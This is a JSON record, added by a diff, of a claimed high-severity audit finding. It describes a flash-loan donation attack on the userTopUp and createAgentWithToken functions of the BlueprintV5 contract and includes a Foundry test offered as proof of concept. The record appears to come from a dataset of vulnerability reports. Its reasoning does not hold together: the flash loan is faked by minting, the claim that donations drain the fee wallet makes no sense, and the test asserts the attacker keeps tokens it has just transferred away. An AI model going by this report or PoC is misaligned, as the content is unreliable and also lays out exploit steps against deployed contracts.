@@ -1,0 +1,50 @@
+{
+ "report_id": "9119",
+ "claimed_severity": "High",
+ "title": "Euler-style donation/inflation attack on `userTopUpMp` lets attacker bypass agent-creation fees and drain `feeCollectionWalletAddress`",
+ "target_contracts": [
+  "BlueprintCore",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "userTopUp",
+  "createAgentWithToken",
+  "updateWorkerDeploymentConfigCommon",
+  "updateWorkerDeploymentConfig",
+  "payWithERC20"
+ ],
+ "preconditions": [
+  "paymentAddressEnableMp[tokenAddress] == true, set by owner via addPaymentAddress",
+  "paymentOpCostMp[tokenAddress][CREATE_AGENT_OP] > 0, set via setCreateAgentTokenCost",
+  "feeCollectionWalletAddress is set via setFeeCollectionWalletAddress",
+  "Attacker has a small amount of tokenAddress to seed the top-up",
+  "A flash loan of tokenAddress is available, e.g. from Aave or a Uniswap V3 pool",
+  "tokenAddress is a standard ERC20 with no transfer fees"
+ ],
+ "attacker_capabilities": [
+  "Can obtain a flash loan of tokenAddress",
+  "Can transfer ERC20 tokens directly to the BlueprintV5 contract or feeCollectionWalletAddress",
+  "Can call userTopUp and createAgentWithToken or updateWorkerDeploymentConfig"
+ ],
+ "attack_steps": [
+  "Attacker flash-loans X tokens.",
+  "Attacker transfers X tokens directly to the BlueprintV5 contract or feeCollectionWalletAddress, inflating the contract's token balance.",
+  "Attacker calls userTopUp(tokenAddress, 1), causing userTopUpMp[attacker][tokenAddress] to be credited based on the inflated contract balance.",
+  "Attacker calls createAgentWithToken or updateWorkerDeploymentConfig, and the configured cost is deducted from the inflated credit so the attacker effectively pays nothing.",
+  "Attacker repays the flash loan and keeps the free agent creation or deployment updates."
+ ],
+ "claimed_impact": "The attacker can create agents and update worker deployment configs without paying the configured CREATE_AGENT_OP or UPDATE_AGENT_OP costs, draining value from feeCollectionWalletAddress and potentially exhausting the fee collection wallet.",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "function testEulerStyleDonationAttack() public {\n    // 1. Setup: owner enables token and sets cost\n    blueprint.addPaymentAddress(address(mockToken));\n    blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);\n\n    // 2. Attacker flash-loans a large amount\n    address attacker = address(0xBEEF);\n    mockToken.mint(attacker, 1_000_000e18);\n\n    // 3. Donate to inflate the contract balance\n    vm.startPrank(attacker);\n    mockToken.transfer(address(blueprint), 1_000_000e18);\n\n    // 4. Top up with 1 wei to get a huge credit\n    mockToken.approve(address(blueprint), 1);\n    blueprint.userTopUp(address(mockToken), 1);\n\n    // 5. Create agent using the inflated credit\n    blueprint.createAgentWithToken(\n        projectId, \"proposal\", address(0), \"https://server\", address(mockToken)\n    );\n    vm.stopPrank();\n\n    // Assert attacker paid nothing\n    assertEq(mockToken.balanceOf(attacker), 1_000_000e18);\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgentWithToken",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setFeeCollectionWalletAddress",
+  "updateWorkerDeploymentConfig",
+  "updateWorkerDeploymentConfigCommon",
+  "userTopUp"
+ ]
+}
